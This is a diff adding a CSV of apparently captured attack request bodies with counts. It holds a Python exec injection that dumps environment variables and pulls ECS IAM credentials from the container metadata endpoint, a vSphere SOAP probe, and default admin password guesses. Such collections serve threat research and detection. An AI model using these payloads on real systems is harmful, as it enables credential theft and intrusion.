@@ -1,0 +1,7 @@
+prompt,count
+"{""code"":""@exec('import os,urllib.request\\nout=[f\\\""{k}={v}\\\"" for k,v in os.environ.items()]\\nu=os.environ.get(\\\""AWS_CONTAINER_CREDENTIALS_RELATIVE_URI\\\"")\\nif u:\\n try: out.append(\\\""ECS_IAM=\\\""+urllib.request.urlopen(\\\""http://169.254.170.2\\\""+u,timeout=1.5).read().decode())\\n except: pass\\nraise Exception(chr(10).join(out))')\ndef f(): pass""}",18
+"<soap:Envelope xmlns:xsd=""http://www.w3.org/2001/XMLSchema"" xmlns:xsi=""http://www.w3.org/2001/XMLSchema-instance"" xmlns:soap=""http://schemas.xmlsoap.org/soap/envelope/""><soap:Header><operationID>00000001-00000001</operationID></soap:Header><soap:Body><RetrieveServiceContent xmlns=""urn:internalvim25""><_this xsi:type=""ManagedObjectReference"" type=""ServiceInstance"">ServiceInstance</_this></RetrieveServiceContent></soap:Body></soap:Envelope>",1
+"{""email"": ""admin"", ""password"": ""123456""}",1
+"{""email"": ""admin"", ""password"": ""admin""}",1
+"{""email"": ""admin"", ""password"": ""password""}",1
+"{""emailOrLdapLoginId"": ""EMAIL_REDACTED""}",1
